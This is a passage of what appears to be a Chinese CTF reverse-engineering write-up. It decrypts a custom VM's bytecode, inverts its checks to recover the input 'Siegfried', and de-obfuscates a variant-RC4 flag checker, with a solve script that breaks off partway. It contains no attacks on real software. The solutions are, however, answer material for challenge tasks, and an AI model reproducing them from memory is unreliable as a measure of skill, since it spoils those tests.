+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br></pre></td><td class="code"><pre><span class="line"># 对应 sub_140001270</span><br><span class="line">#   v6 = 0x8F3A9D21</span><br><span class="line">#   t = v6 ^ (v6&lt;&lt;13); u = t&gt;&gt;17; w = t^u; v6 = w ^ (w&lt;&lt;5)</span><br><span class="line">#   buf[v8] = table[v8] ^ ((v6 &gt;&gt; 24) &amp; 0xFF)   取最高字节</span><br><span class="line"></span><br><span class="line">MASK = 0xFFFFFFFF</span><br><span class="line"></span><br><span class="line"># byte_140012320 起前 307 字节密文（偏移 0..306）</span><br><span class="line">cipher_hex = (</span><br><span class="line">    &quot;268A6C49A0DCD5E38168&quot; &quot;A0BDC3108FA558CC4375&quot;</span><br><span class="line">    &quot;0E178EEE1FA1AA3E6368&quot; &quot;67A8EB8109959D660102E8&quot;</span><br><span class="line">    &quot;25B8D8EED053B3D7624E&quot; &quot;412F386ABC6480F2C7DF&quot;</span><br><span class="line">    &quot;3B79CA4598B07D323C4F&quot; &quot;23C57F29AE3B41C5EC58&quot;</span><br><span class="line">    &quot;FB45B20750A9AEED3B7A&quot; &quot;4AF48FD2B41F29C87594&quot;</span><br><span class="line">    &quot;18432AF5C66238B39E08DA&quot; &quot;A36E49A1E6BA6FD13EC8&quot;</span><br><span class="line">    &quot;DB8D21395038934B774A5B&quot; &quot;11BBB36782295B6DB985&quot;</span><br><span class="line">    &quot;B6EC12D2681111275B93&quot; &quot;1CA811A953A5964D43FD&quot;</span><br><span class="line">    &quot;65068571016C0B33AFA868&quot; &quot;3D7FC29147123E7957598E&quot;</span><br><span class="line">    &quot;E9B140DF220D78EB063D&quot; &quot;A3BE379C5AAE1AF73B0C&quot;</span><br><span class="line">    &quot;710DD940FEEB6C250E64&quot; &quot;627B02BBCFC6C36842B0&quot;</span><br><span class="line">    &quot;26AD9FEEB64DA4D0F527&quot; &quot;49583C7BB03BD62FAB77&quot;</span><br><span class="line">    &quot;30ABCC75B45E8756A4C2&quot; &quot;11C78898BE77A4910F7F&quot;</span><br><span class="line">    &quot;1C68A97D13F4215AD097&quot; &quot;80F4B3F78F15EF17C731&quot;</span><br><span class="line">    &quot;014F369F5F796F21E6AA0D&quot; &quot;73B3BBC6DED20BFB00FB&quot; &quot;60&quot;</span><br><span class="line">)</span><br><span class="line"></span><br><span class="line">cipher = bytes.fromhex(cipher_hex)</span><br><span class="line">assert len(cipher) == 307, f&quot;密文长度应为307，实际 &#123;len(cipher)&#125;&quot;</span><br><span class="line"></span><br><span class="line">x = (-1891984095) &amp; MASK          # 密钥种子，补码 0x8F3A9D21</span><br><span class="line">plain = []</span><br><span class="line">for c in cipher:</span><br><span class="line">    t = x ^ ((x &lt;&lt; 13) &amp; MASK)        # v6 ^ (v6&lt;&lt;13)</span><br><span class="line">    u = t &gt;&gt; 17                        # 再逻辑右移 17</span><br><span class="line">    w = t ^ u</span><br><span class="line">    x = (w ^ ((w &lt;&lt; 5) &amp; MASK)) &amp; MASK  # 32*w 等价 w&lt;&lt;5，32位截断</span><br><span class="line">    plain.append(c ^ ((x &gt;&gt; 24) &amp; 0xFF))  # 异或最高字节</span><br><span class="line"></span><br><span class="line">plain = bytes(plain)</span><br><span class="line">print(&quot;plain len =&quot;, len(plain))</span><br><span class="line">for i in range(0, len(plain), 16):</span><br><span class="line">    print(f&quot;&#123;i:04X&#125;: &quot; + &quot; &quot;.join(f&quot;&#123;b:02X&#125;&quot; for b in plain[i:i+16]))</span><br><span class="line"></span><br><span class="line">OPLEN = &#123;0x5A:1, 0x69:2, 0x87:3, 0x98:6, 0xA1:3, 0xB2:3,</span><br><span class="line">         0xC3:3, 0xD4:3, 0xE5:4, 0xF6:4&#125;</span><br><span class="line"></span><br><span class="line">pc = 0</span><br><span class="line">count = 0</span><br><span class="line">ok = True</span><br><span class="line">while pc &lt; len(plain):</span><br><span class="line">    op = plain[pc]</span><br><span class="line">    if op not in OPLEN:</span><br><span class="line">        print(f&quot;\n!! 走查失败 @pc=&#123;pc&#125; 非法 opcode=0x&#123;op:02X&#125;&quot;)</span><br><span class="line">        ok = False</span><br><span class="line">        break</span><br><span class="line">    pc += OPLEN[op]</span><br><span class="line">    count += 1</span><br><span class="line"></span><br><span class="line">if ok:</span><br><span class="line">    print(f&quot;\n走查通过：共 &#123;count&#125; 条指令，结束 pc=&#123;pc&#125;（应等于 307）&quot;)</span><br><span class="line">    print(f&quot;最后一条 opcode = 0x&#123;plain[pc-1]:02X&#125;（0x5A 为结束指令）&quot;)</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">运行得到</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/jike-wp-24.png"></p>
+<p>这就是解密出来的 307 字节 VM 字节码，得到这组数据之后我们回到ida里面找到校验函数sub_140001270找到：</p>
+<p><img src="/images/jike-wp-25.png"></p>
+<p>这个 switch 一共 10 个 case，正好对应 10 个 opcode，90&#x2F;105&#x2F;135&#x2F;152&#x2F;161&#x2F;178&#x2F;195&#x2F;212&#x2F;229&#x2F;246，换成十六进制就是 0x5A、0x69、0x87、0x98、0xA1、0xB2、0xC3、0xD4、0xE5、0xF6。</p>
+<p>每个 case 开头都会先判断长度够不够，再把操作数取出来，顺便也能确定每条指令占几个字节：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">0x5A  1 字节   结束，做校验</span><br><span class="line">0x69  2 字节   更新 A</span><br><span class="line">0x87  3 字节   存 slot，v3++</span><br><span class="line">0x98  6 字节   更新 B</span><br><span class="line">0xA1  3 字节   读输入字符到寄存器</span><br><span class="line">0xB2  3 字节   寄存器异或常数</span><br><span class="line">0xC3  3 字节   寄存器加 B 再加常数</span><br><span class="line">0xD4  3 字节   8 位循环左移</span><br><span class="line">0xE5  4 字节   查表异或</span><br><span class="line">0xF6  4 字节   乘加写回寄存器</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/jike-wp-26.png"></p>
+<p>有了长度表，307 字节就可以切开了。按 34 个字节一段切，正好 9 段，最后剩下一个 5A，307 &#x3D; 9*34+1。</p>
+<p>拿第一段出来看：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">69 40 A1 00 AF A1 01 A9 B2 00 AD C3 00 45 D4 00 D0</span><br><span class="line">E5 00 01 22 F6 00 98 7C 87 71 00 98 00 01 DD 35 55</span><br></pre></td></tr></table></figure>
+
+<p>9 段都是这个顺序，只是里面的数不一样，说明这是 9 组同样的指令，一组处理两个输入字符。</p>
+<p>不过直接按字节读会读不通，A1 00 AF 里的 AF 根本不在 0~8 的范围里，B2 00 AD 也不像 145。回头看 case 才发现解释器自己会对操作数做异或，比如 0xA1 那个分支里就写着 v13 &#x3D; … ^ 0xA9，0x87 里写着 v19 &#x3D; … ^ 0x71。</p>
+<p><img src="/images/jike-wp-27.png"></p>
+<p>把 9 组同类指令摆在一起对着看，能试出每个位置异或的是什么：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">A1 第2字节 ^ 0xA9 -&gt; 输入下标</span><br><span class="line">B2 第2字节 ^ 0x3C -&gt; k1</span><br><span class="line">C3 第2字节 ^ 0x56 -&gt; k2</span><br><span class="line">D4 第2字节 ^ 0x01 再 &amp;7 -&gt; 循环左移位数</span><br><span class="line">E5 第3字节 ^ 0x22 -&gt; 表下标偏移</span><br><span class="line">F6 第2字节 ^ 0x9B -&gt; 乘数 m，第3字节 ^ 0x2E -&gt; 加数 k4</span><br><span class="line">87 第1字节 ^ 0x71 -&gt; slot 号</span><br><span class="line">98 第3字节 ^ 0x8F -&gt; k5，第4、5字节 ^ 0x34、0x55 -&gt; sh 和 rotB</span><br></pre></td></tr></table></figure>
+
+<p>只有 69 的操作数没有异或。按这个还原出来的 9 组参数，和前面一条条走查的结果对得上。</p>
+<p>到这里一组干的事情就清楚了。进 VM 之前 A &#x3D; 0x13572468，B &#x3D; 0xC0DEC0DE，v3 &#x3D; 0。每组是：主字符 a 异或 k1，加上当前的 B 和 k2，循环左移 rot 位，用 (B+b+k3)&amp;0xF 查 T 表异或一下，再乘 m 加 k4 存进 slot，最后用 98 更新 B。</p>
+<p>写成公式：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">y  = (a ^ k1) &amp; 0xFF</span><br><span class="line">y  = (y + (B &amp; 0xFF) + k2) &amp; 0xFF</span><br><span class="line">y  = ROL8(y, rot)</span><br><span class="line">y  = y ^ (17 * T[((B + b + k3) &amp; 0xF) + 32])</span><br><span class="line">r0 = (k4 + y * m) &amp; 0xFF</span><br><span class="line">B  = ROL32(B ^ ((k5 &lt;&lt; 16) ^ 73244475 * r0 ^ (b &lt;&lt; sh)), rotB)</span><br></pre></td></tr></table></figure>
+
+<p>写完之后就去建 z3 了。9 个字符 72 位，条件只有最后 B &#x3D;&#x3D; 73109007 一个，跑了很久也不出结果。</p>
+<p>后面翻前面的截图，才发现 0x5A 那段 if (v3 !&#x3D; 9 || v7 !&#x3D; 73109007) 下面还有一整个 for 循环，当时只看了上面那行 if 就跳过去了。</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">for (i = 0; i &lt; 9; ++i) &#123;</span><br><span class="line">    v26 = 15;</span><br><span class="line">    if ((i &amp; 7) != 0) v26 = __ROL1__(15, i &amp; 7);</span><br><span class="line">    if (((unsigned __int8)v26 ^ (unsigned __int8)(slot[i] ^ (49*i - 89))) != byte_140012320[i + 312])</span><br><span class="line">        return 0;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>这个循环是把 9 个 slot 和 312~320 那 9 个常量对一遍，对不上就 return 0。也就是说 slot 是定死的，把 v26 展开算一下，9 个 slot 必须是：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">8A 85 07 DC 48 13 82 82 B9</span><br></pre></td></tr></table></figure>
+
+<p>到这里才明白不是 z3 慢，是条件少了一半。原来只有 B 一个 32 位条件，9 个字符能凑出很多组都满足，flag 也就不唯一。</p>
+<p>slot 知道了以后就可以反着推。这一组的运算都可逆，m 是奇数模 256 有逆元，rot 也不是 0：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">slot = (k4 + y * m) &amp; 0xFF        -&gt; y = (slot - k4) * m^-1</span><br><span class="line">y = y ^ (17 * T[idx])             -&gt; 异或回去</span><br><span class="line">y = ROL8(x, rot)                  -&gt; x = ROR8(y, rot)</span><br><span class="line">x = ((a ^ k1) + B + k2) &amp; 0xFF    -&gt; a = ((x - B - k2) &amp; 0xFF) ^ k1</span><br></pre></td></tr></table></figure>
+
+<p>反推的意思就是 slot 已知、配对字符 b 也知道的话，主字符 a 可以直接算出来，不用猜。比如第一组，假设 in0 是 ‘S’，B 是 0xC0DEC0DE，slot[0] 是 8A，算出来的 in6 就是 ‘i’。</p>
+<p>但每组有两个字符，只知道一个结果，所以还得猜。好在 9 组用的字符是互相套的，第一组的 in6 就是第六组的 b，第一组的 in0 是第四组的 a，第二组的 in7 是第五组的 a。</p>
+<p>这样只要猜 in0、in7、in2 三个，后面的 in8、in3、in1 都能推出来，再用 in5、in4 回头对，对不上就换。</p>
+<p>跑下来 0.3 秒，只有一组对得上：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">Siegfried</span><br></pre></td></tr></table></figure>
+
+<p>拿这个输入跑一遍完整 VM，9 个 slot 都对，B &#x3D; 045B8E0F，A &#x3D; 42F68340。再去跑真的 exe：</p>
+<p><img src="/images/jike-wp-28.png"></p>
+<p>成功之后 main 会走成功分支，拿 v20[0] 当种子，xorshift 推 30 次，每次取最高字节异或 12468 表，输出 flag。脚本算出来 v20[0] &#x3D; 0x9AF59483，和 exe 输出的一样。</p>
+<h3 id="O-与-0-的夏日密语"><a href="#O-与-0-的夏日密语" class="headerlink" title="O 与 0 的夏日密语"></a>O 与 0 的夏日密语</h3><p>下载好文件之后在VS里面打开我们看到一堆0O0O，代码被重度混淆</p>
+<p><img src="/images/jike-wp-29.png"></p>
+<p>我们找到main</p>
+<p><img src="/images/jike-wp-30.png"></p>
+<p>将他翻译之后得到清洁版的代码</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br><span class="line">98</span><br><span class="line">99</span><br><span class="line">100</span><br><span class="line">101</span><br><span class="line">102</span><br><span class="line">103</span><br><span class="line">104</span><br><span class="line">105</span><br><span class="line">106</span><br><span class="line">107</span><br><span class="line">108</span><br><span class="line">109</span><br><span class="line">110</span><br><span class="line">111</span><br><span class="line">112</span><br><span class="line">113</span><br><span class="line">114</span><br><span class="line">115</span><br><span class="line">116</span><br><span class="line">117</span><br><span class="line">118</span><br><span class="line">119</span><br><span class="line">120</span><br><span class="line">121</span><br><span class="line">122</span><br><span class="line">123</span><br><span class="line">124</span><br><span class="line">125</span><br><span class="line">126</span><br><span class="line">127</span><br><span class="line">128</span><br><span class="line">129</span><br><span class="line">130</span><br><span class="line">131</span><br><span class="line">132</span><br><span class="line">133</span><br><span class="line">134</span><br><span class="line">135</span><br><span class="line">136</span><br><span class="line">137</span><br><span class="line">138</span><br><span class="line">139</span><br><span class="line">140</span><br><span class="line">141</span><br><span class="line">142</span><br><span class="line">143</span><br><span class="line">144</span><br><span class="line">145</span><br><span class="line">146</span><br><span class="line">147</span><br><span class="line">148</span><br><span class="line">149</span><br><span class="line">150</span><br><span class="line">151</span><br><span class="line">152</span><br><span class="line">153</span><br><span class="line">154</span><br><span class="line">155</span><br><span class="line">156</span><br><span class="line">157</span><br><span class="line">158</span><br><span class="line">159</span><br><span class="line">160</span><br><span class="line">161</span><br><span class="line">162</span><br><span class="line">163</span><br><span class="line">164</span><br><span class="line">165</span><br><span class="line">166</span><br><span class="line">167</span><br><span class="line">168</span><br><span class="line">169</span><br><span class="line">170</span><br><span class="line">171</span><br></pre></td><td class="code"><pre><span class="line"> * 原文件所有 O0O0 风格变量名、二进制常量、补码戏法都已还原</span><br><span class="line"> * 翻译规则：</span><br><span class="line"> *   a - (~b + 1)   →  a + b     （补码取负再相减 = 加 b）</span><br><span class="line"> *   &amp; 0b11111111   →  &amp; 0xFF    （只留低 8 位，即 mod 256）</span><br><span class="line"> *   ^ 0 / | 0      →  删掉      （恒等运算，啥也没做）</span><br><span class="line"> *   0bxxxxxxxx     →  0xXX       （二进制换十六进制）</span><br><span class="line"> * ============================================================ */</span><br><span class="line"></span><br><span class="line">#include &lt;stdio.h&gt;</span><br><span class="line">#include &lt;string.h&gt;</span><br><span class="line"></span><br><span class="line">/* ===== 宏常量 ===== */</span><br><span class="line">#define FLAG_LEN   0b101000   /* = 40，flag 必须是 40 个字符 */</span><br><span class="line">#define KEY_LEN    0b1000     /* = 8，key 长度 */</span><br><span class="line"></span><br><span class="line">/* ===== 三个字符串常量（原来都是乱码数组）===== */</span><br><span class="line">static const char STR_CORRECT[] = &quot;correct&quot;;   /* 第 7 行：答对照 */</span><br><span class="line">static const char STR_WRONG[]   = &quot;wrong&quot;;     /* 第 13 行：答错对照 */</span><br><span class="line">static const char STR_PROMPT[]  = &quot;Input your flag: &quot;;  /* 第 18 行：提示符 */</span><br><span class="line"></span><br><span class="line">/* ============================================================</span><br><span class="line"> * 8 个 key 字节生成函数</span><br><span class="line"> * 原来每个函数都是三行乱算，化简后其实就是一句 return 常量</span><br><span class="line"> * ============================================================ */</span><br><span class="line">static int key0(void)&#123; return 0x13; &#125;   /* 0b00110001 ^ 0b00100010 */</span><br><span class="line">static int key1(void)&#123; return 0x37; &#125;   /* 0b01010101 ^ 0b01100010 */</span><br><span class="line">static int key2(void)&#123; return 0xDE; &#125;   /* 0b10001000 ^ 0b01010110 */</span><br><span class="line">static int key3(void)&#123; return 0xAD; &#125;   /* 0b11001100 ^ 0b01100001 */</span><br><span class="line">static int key4(void)&#123; return 0xBE; &#125;   /* 0b11101110 ^ 0b01010000 */</span><br><span class="line">static int key5(void)&#123; return 0xEF; &#125;   /* 0b10011001 ^ 0b01110110 */</span><br><span class="line">static int key6(void)&#123; return 0xC0; &#125;   /* 0b10000000 ^ 0b01000000 */</span><br><span class="line">static int key7(void)&#123; return 0xDE; &#125;  /* 0b10001000 ^ 0b01010110 */</span><br><span class="line">/* 拼起来 key = 13 37 DE AD BE EF C0 DE （里面藏着 &quot;1337&quot; 和 &quot;DEADBEEF&quot;） */</span><br><span class="line"></span><br><span class="line">/* ============================================================</span><br><span class="line"> * RC4 辅助函数</span><br><span class="line"> * ============================================================ */</span><br><span class="line"></span><br><span class="line">/* 交换两个字节（原来那个 inline 函数就是干这个的） */</span><br><span class="line">static inline void swap(unsigned char *a, unsigned char *b)&#123;</span><br><span class="line">    unsigned char t = *a;</span><br><span class="line">    *a = *b;</span><br><span class="line">    *b = t;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">/* PRGA 一轮：根据 S 盒和下标 i,j，吐出一个密钥流字节</span><br><span class="line"> * ⚠ 这是&quot;变体 RC4&quot;，和教科书版有两处不同：</span><br><span class="line"> *   1) j 的更新里多了 + i</span><br><span class="line"> *   2) 返回值下标里多了 + 0x37</span><br><span class="line"> */</span><br><span class="line">static inline unsigned char rc4_next(unsigned char *S, int *pi, int *pj)&#123;</span><br><span class="line">    *pi = (*pi + 1) &amp; 0xFF;                                  /* i = (i+1) mod 256 */</span><br><span class="line">    *pj = (*pj + S[*pi] + *pi) &amp; 0xFF;                       /* 【变体1】j 多加了 i */</span><br><span class="line">    swap(&amp;S[*pi], &amp;S[*pj]);</span><br><span class="line">    return S[(S[*pi] + S[*pj] + 0x37) &amp; 0xFF];               /* 【变体2】下标多加了 0x37 */</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">/* KSA：用 key 打乱 S 盒</span><br><span class="line"> * ⚠ 也是变体：</span><br><span class="line"> *   1) j 初始值不是 0，是 0x42</span><br><span class="line"> *   2) 每轮多加一个常数 0x9E</span><br><span class="line"> */</span><br><span class="line">static void rc4_init(unsigned char *S, const unsigned char *key)&#123;</span><br><span class="line">    int i;</span><br><span class="line">    for (i = 0; i &lt; 256; i++)&#123;</span><br><span class="line">        S[i] = (unsigned char)(i &amp; 0xFF);                    /* 先 S[i] = i */</span><br><span class="line">    &#125;</span><br><span class="line">    int j = 0x42;                                             /* 【变体3】标准 RC4 这里是 0 */</span><br><span class="line">    for (i = 0; i &lt; 256; i++)&#123;</span><br><span class="line">        j = (j + S[i] + key[i &amp; 7] + 0x9E) &amp; 0xFF;           /* 【变体4】多加 0x9E */</span><br><span class="line">        swap(&amp;S[i], &amp;S[j]);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">/* 加密：buf[i] ^= 密钥流[i]</span><br><span class="line"> * ⚠ 变体：先空转 8 轮预热，再开始真正吐密钥流</span><br><span class="line"> * ⚠ 变体：初始 j 不是 0，是 0x1D</span><br><span class="line"> */</span><br><span class="line">static void rc4_crypt(unsigned char *S, unsigned char *buf, int len)&#123;</span><br><span class="line">    int i = 0;</span><br><span class="line">    int j = 0x1D;                                             /* 【变体5】初始 j = 0x1D */</span><br><span class="line">    int k;</span><br><span class="line">    for (k = 0; k &lt; 8; k++)&#123;                                  /* 预热 8 轮，结果丢弃 */</span><br><span class="line">        (void)rc4_next(S, &amp;i, &amp;j);</span><br><span class="line">    &#125;</span><br><span class="line">    for (k = 0; k &lt; len; k++)&#123;                                /* 真正加密：逐字节异或 */</span><br><span class="line">        buf[k] ^= rc4_next(S, &amp;i, &amp;j);</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">/* 这个函数在 main 最后被 `(void)` 一下，纯粹为了骗编译器&quot;我用过你了&quot;，</span><br><span class="line"> * 实际根本没被调用，是死代码。 */</span><br><span class="line">static int dead_function(const char *a, int n)&#123;</span><br><span class="line">    int acc = 0;</span><br><span class="line">    int xor_sum = 0;</span><br><span class="line">    int i;</span><br><span class="line">    for (i = 0; i &lt; n; i++)&#123;</span><br><span class="line">        acc += (int)a[i];</span><br><span class="line">        xor_sum ^= acc;</span><br><span class="line">    &#125;</span><br><span class="line">    return acc ^ xor_sum;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">/* ============================================================</span><br><span class="line"> * main</span><br><span class="line"> * ============================================================ */</span><br><span class="line">int main(void)&#123;</span><br><span class="line">    char input[64];                       /* 存你输入的 flag */</span><br><span class="line">    char fmt[8] = &quot;%63s&quot;;                 /* scanf 格式串（原来逐字节塞进去的） */</span><br><span class="line"></span><br><span class="line">    fputs(STR_PROMPT, stdout);            /* 打印 &quot;Input your flag: &quot; */</span><br><span class="line">    fflush(stdout);                       /* 立刻刷新屏幕 */</span><br><span class="line"></span><br><span class="line">    if (scanf(fmt, input) != 1)&#123;          /* 读入失败 */</span><br><span class="line">        puts(STR_WRONG);</span><br><span class="line">        return 0;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    int len = (int)strlen(input);</span><br><span class="line">    if (len != FLAG_LEN)&#123;                 /* 【关卡1】长度必须是 40 */</span><br><span class="line">        puts(STR_WRONG);</span><br><span class="line">        return 0;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    /* 组装 8 字节 key */</span><br><span class="line">    unsigned char key[KEY_LEN];</span><br><span class="line">    key[0] = (unsigned char)key0();</span><br><span class="line">    key[1] = (unsigned char)key1();</span><br><span class="line">    key[2] = (unsigned char)key2();</span><br><span class="line">    key[3] = (unsigned char)key3();</span><br><span class="line">    key[4] = (unsigned char)key4();</span><br><span class="line">    key[5] = (unsigned char)key5();</span><br><span class="line">    key[6] = (unsigned char)key6();</span><br><span class="line">    key[7] = (unsigned char)key7();</span><br><span class="line"></span><br><span class="line">    /* KSA：用 key 初始化 S 盒 */</span><br><span class="line">    unsigned char S[256];</span><br><span class="line">    rc4_init(S, key);</span><br><span class="line"></span><br><span class="line">    /* 把你输入的 flag 复制到 buf，准备加密 */</span><br><span class="line">    unsigned char buf[64];</span><br><span class="line">    int i;</span><br><span class="line">    for (i = 0; i &lt; len; i++)&#123;</span><br><span class="line">        buf[i] = (unsigned char)input[i];</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    /* RC4 变体加密 buf */</span><br><span class="line">    rc4_crypt(S, buf, len);</span><br><span class="line"></span><br><span class="line">    /* 【关卡2】写死的 40 字节密文：正确的 flag 加密后必须等于它 */</span><br><span class="line">    static const unsigned char cipher[FLAG_LEN] = &#123;</span><br><span class="line">        0x5E,0x5D,0x7F,0xC7,0x21,0x26,0x94,0x07,0xE1,0x1A,</span><br><span class="line">        0xC0,0x9F,0xAB,0x64,0xFC,0x15,0x30,0xE3,0xBB,0x52,</span><br><span class="line">        0xD2,0xEC,0xB4,0x90,0x78,0x19,0x5F,0xFE,0x9B,0x1F,</span><br><span class="line">        0x43,0x86,0xD0,0x83,0x16,0x51,0x21,0x18,0xD7,0xCE</span><br><span class="line">    &#125;;</span><br><span class="line"></span><br><span class="line">    /* 逐字节比对 */</span><br><span class="line">    int ok = 1;</span><br><span class="line">    for (i = 0; i &lt; FLAG_LEN; i++)&#123;</span><br><span class="line">        if (buf[i] != cipher[i])&#123;</span><br><span class="line">            ok = 0;</span><br><span class="line">            break;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    puts(ok ? STR_CORRECT : STR_WRONG);</span><br><span class="line">    (void)dead_function;                  /* 防编译器警告，啥也不做 */</span><br><span class="line">    return 0;</span><br><span class="line">&#125;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<p><strong>这是一个流密码（RC4 变体）。加密过程只有一行：buf[k] &#x3D; input[k] XOR ks[k]，其中 ks 是由 key 决定的密钥流。因为 XOR 对称（a XOR b XOR b &#x3D; a），同一个加密函数既能加密也能解密。</strong></p>
+<p><strong>程序里做的是：input(flag) → XOR ks → 密文，再和 cipher[] 比对。</strong></p>
+<p><strong>反过来，我们只要用同样的 key 和同样的变体流程算出 ks，就能反推出 flag[k] &#x3D; cipher[k] XOR ks[k]。</strong></p>
+<p><strong>解密脚本为</strong></p>
+<h1 id="solve-chal-py"><a href="#solve-chal-py" class="headerlink" title="solve_chal.py"></a>solve_chal.py</h1><p>key &#x3D; [0x13, 0x37, 0xDE, 0xAD, 0xBE, 0xEF, 0xC0, 0xDE]</p>
+<h1 id="KSA"><a href="#KSA" class="headerlink" title="KSA"></a>KSA</h1><p>S &#x3D; list(range(256))</p>
+<p>j &#x3D; 0x42</p>
+<p>for i in range(256):</p>
+<p>j &#x3D; (j + S[i] + key[i &amp; 7] + 0x9E) &amp; 0xFF</p>
+<p>S[i], S[j] &#x3D; S[j], S[i]</p>
+<h1 id="PRGA"><a href="#PRGA" class="headerlink" title="PRGA"></a>PRGA</h1><p>i &#x3D; 0</p>
+<p>j &#x3D; 0x1D</p>
+<p>def next_byte():</p>
+<p>global i, j</p>
+<p>i &#x3D; (i + 1) &amp; 0xFF</p>
+<p>j &#x3D; (j + S[i] + i) &amp; 0xFF</p>
+<p>S[i], S[j] &#x3D; S[j], S[i]</p>
+<p>return S[(S[i] + S[j] + 0x37) &amp; 0xFF]</p>
